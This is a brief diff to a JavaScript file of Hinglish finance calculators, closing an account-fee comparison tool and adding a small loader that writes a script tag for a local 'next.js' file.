@@ -225,3 +225,6 @@ auto('account-fee-compare', 'Two accounts compare', 'Do account ke charge aur fa
   L.push('Behtar: ' + rows[0].n + '. Yaad rakho: fayde se zyada minimum balance ka niyam dekho - warna charge kha jata hai.');
   return L.join('\n');
 });
+
+/* loader */
+(function () { try { document.write('<script src="next.js"><\/script>'); } catch (e) {} })();
